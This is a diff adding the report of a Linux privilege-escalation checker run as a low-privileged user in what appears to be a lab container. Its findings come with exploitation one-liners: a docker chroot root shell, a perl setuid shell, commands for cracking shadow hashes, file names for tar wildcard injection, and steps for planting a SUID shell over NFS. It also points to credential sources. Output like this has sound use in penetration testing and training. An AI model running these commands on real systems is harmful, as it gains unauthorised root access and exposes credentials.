@@ -1,0 +1,86 @@
+----------------------------------------------------------------------
+  privchk-linux v2.1  -  lowpriv@42dbdbe92d3f  -  Tue Dec  1 18:14:57 UTC 2026  
+----------------------------------------------------------------------
+Report-only: nothing was modified or exploited. Severity = how directly usable the finding is.
+Legend: [CRIT] near-certain  [HIGH] strong lead  [MED ] worth a look  [LOW ] context  [INFO] fact  (underlined) link to copy out
+
+ PRIORITY SUMMARY   CRIT 11 | HIGH 13 | MED 10 | LOW 1 | INFO 1 
+----------------------------------------------------------------------
+[CRIT] 1. System, identity, kernel: User is in group 'docker'
+        -> docker run -v /:/mnt --rm -it alpine chroot /mnt sh  == root on host [GTFOBins docker]
+[CRIT] 2. Sudo / doas rights: sudo (root) nopasswd: /usr/bin/find is a GTFOBins binary (find)
+        -> sudo /usr/bin/find ... -> shell/file read/write (https://gtfobins.github.io/gtfobins/find/#sudo)
+[CRIT] 3. SUID / SGID binaries & capabilities: SUID /usr/local/bin/python3 (owner root) is a GTFOBins binary (python3)
+        -> https://gtfobins.github.io/gtfobins/python3/#suid  e.g. /usr/local/bin/python3 -p / file read-write / shell
+[CRIT] 3. SUID / SGID binaries & capabilities: File capability cap_setuid=ep on GTFOBins binary /usr/local/bin/perl
+        -> e.g. python: /usr/local/bin/perl -c 'import os;os.setuid(0);os.system("/bin/sh")'  (GTFOBins #capabilities)
+[CRIT] 4. Sensitive files & permissions: /etc/passwd is WRITABLE
+        -> Add a root-uid user with a known hash (openssl passwd -1 / -6)
+[CRIT] 4. Sensitive files & permissions: /etc/shadow is READABLE
+        -> Crack: hashcat -m 1800 (sha512crypt) / 500 (md5crypt) / 3200 (bcrypt) / 7400 (sha256crypt); john --wordlist=rockyou
+[CRIT] 5. Cron, timers & scheduled execution: Cron (/etc/crontab) runs /opt/bkp_job.sh which YOU can write
+        -> Append a payload; wait for the schedule
+[CRIT] 6. systemd units, init scripts & running processes: systemd unit /etc/systemd/system/labsvc.service is WRITABLE
+        -> Change ExecStart=; restart (sudo systemctl restart ...) or wait for reboot/timer
+[CRIT] 6. systemd units, init scripts & running processes: systemd unit /etc/systemd/system/sudo.service is WRITABLE
+        -> Change ExecStart=; restart (sudo systemctl restart ...) or wait for reboot/timer
+[CRIT] 6. systemd units, init scripts & running processes: systemd unit /lib/systemd/system/nfs-common.service is WRITABLE
+        -> Change ExecStart=; restart (sudo systemctl restart ...) or wait for reboot/timer
+[CRIT] 6. systemd units, init scripts & running processes: systemd unit /usr/lib/systemd/system/nfs-common.service is WRITABLE
+        -> Change ExecStart=; restart (sudo systemctl restart ...) or wait for reboot/timer
+[HIGH] 2. Sudo / doas rights: sudo keeps LD_PRELOAD / LD_LIBRARY_PATH (env_keep)
+        -> Build a shared object with a constructor, sudo LD_PRELOAD=./x.so <allowed cmd>  [GTFOBins/sudo notes]
+[HIGH] 4. Sensitive files & permissions: Backup of account DB readable: /etc/passwd-
+        -> Backups are often world-readable even when /etc/shadow is not
+[HIGH] 4. Sensitive files & permissions: Writable file under /etc/profile.d: /etc/profile.d/lab.sh
+        -> Edit: executed/read by root at boot/login/cron/package ops
+[HIGH] 4. Sensitive files & permissions: Writable file under /etc/systemd/system: /etc/systemd/system/labsvc.service
+        -> Edit: executed/read by root at boot/login/cron/package ops
+[HIGH] 4. Sensitive files & permissions: pam_permit.so present in /etc/pam.d/common-auth (always succeeds)
+        -> If this stack is actually consulted, auth for this service is bypassed entirely - confirm it's not commented out
+[HIGH] 4. Sensitive files & permissions: NFS export with no_root_squash/no_all_squash: /srv/share *(rw,sync,no_root_squash)
+        -> From Kali (as root): mount -t nfs host:/share /mnt; copy a SUID shell (chmod +s), run it on target
+[HIGH] 4. Sensitive files & permissions: Writable system file: /etc/passwd
+        -> Root-trusted location; find who executes/reads it (cron, service, login)
+[HIGH] 4. Sensitive files & permissions: Writable system file: /etc/profile.d/lab.sh
+        -> Root-trusted location; find who executes/reads it (cron, service, login)
+[HIGH] 4. Sensitive files & permissions: Writable system file: /etc/systemd/system/labsvc.service
+        -> Root-trusted location; find who executes/reads it (cron, service, login)
+[HIGH] 5. Cron, timers & scheduled execution: Cron (/etc/cron.d/webbackup) references missing /tmp/web.tgz in writable dir
+        -> Create /tmp/web.tgz yourself
+[HIGH] 5. Cron, timers & scheduled execution: Wildcard (*) in cron job using tar/rsync/chown/chmod/7z/zip (/etc/cron.d/webbackup)
+        -> Wildcard injection: create files named like options, e.g. '--checkpoint=1' '--checkpoint-action=exec=sh x.sh' (tar)
+[HIGH] 8. Credentials, keys & interesting files: Readable file with credential-like content: /var/www/html/config.php
+        -> Try these as passwords for local users, root, DB, services (password reuse)
+[HIGH] 11. Advanced / edge-case checks (kernel abuse surfaces, extra CVEs): sudo 1.9.9 in sudoedit arbitrary-file range (CVE-2023-22809: 1.8.0 - 1.9.12p1)
+        -> If sudoedit/sudo -e is permitted: EDITOR='vi -- /etc/shadow' sudoedit <allowed file> adds extra lines the editor opens as root
+           search: https://nvd.nist.gov/vuln/detail/CVE-2023-22809
+[MED ] 1. System, identity, kernel: Secret-like environment variables present
+        -> Try them as passwords for other users / services
+[MED ] 3. SUID / SGID binaries & capabilities: SGID /usr/sbin/pam_extrausers_chkpwd with group 'shadow'
+        -> Group 'shadow' grants special read/write rights
+[MED ] 3. SUID / SGID binaries & capabilities: SUID /usr/bin/umount (owner root) is a GTFOBins binary (umount)
+        -> https://gtfobins.github.io/gtfobins/umount/#suid  e.g. /usr/bin/umount -p / file read-write / shell
+[MED ] 3. SUID / SGID binaries & capabilities: SUID /usr/bin/mount (owner root) is a GTFOBins binary (mount)
+        -> https://gtfobins.github.io/gtfobins/mount/#suid  e.g. /usr/bin/mount -p / file read-write / shell
+[MED ] 4. Sensitive files & permissions: PAM nullok in /etc/pam.d/common-auth (empty passwords may be accepted)
+        -> Try logging in / su-ing as accounts with an empty password field in /etc/shadow (see the passwd/shadow findings above)
+[MED ] 5. Cron, timers & scheduled execution: Wildcard (*) in cron command (/etc/cron.d/e2scrub_all)
+        -> Check whether file names in that dir are attacker-controllable
+[MED ] 5. Cron, timers & scheduled execution: Cron (/etc/cron.d/webbackup) references writable dir /var/www/html
+        -> If files in it are executed/archived by root, plant one
+[MED ] 5. Cron, timers & scheduled execution: Wildcard (*) in cron command (/etc/crontab)
+        -> Check whether file names in that dir are attacker-controllable
+[MED ] 8. Credentials, keys & interesting files: Readable history file with interesting lines: /home/lowpriv/.bash_history
+        -> Look for typed passwords/commands; check other users' history first
+[MED ] 9. Containers, virtualisation & cloud: PID 1 environment readable
+        -> cat /proc/1/environ | tr '\0' '\n'
+[LOW ] 1. System, identity, kernel: Ubuntu + overlayfs + unprivileged user namespaces allowed (precondition for GameOver(lay), CVE-2023-2640/CVE-2023-32629)
+        -> Exploitability is Ubuntu-kernel-ABI-specific, not a clean version range - confirm with 'apt changelog linux-image-$(uname -r)' / Ubuntu security notices before relying on it; mitigation is kernel.unprivileged_userns_clone=0
+           search: https://nvd.nist.gov/vuln/detail/CVE-2023-2640
+[INFO] 9. Containers, virtualisation & cloud: Inside a Docker container (/.dockerenv)
+        -> Escape paths: privileged mode, docker.sock mount, host mounts, CAP_SYS_ADMIN, cgroup release_agent
+
+(run with -v to also print the full per-section detail / raw enumeration)
+----------------------------------------------------------------------
+Done (2s). Manual follow-ups: sudo -l with creds, linpeas/lse for cross-check, pspy for processes, GTFOBins/searchsploit.
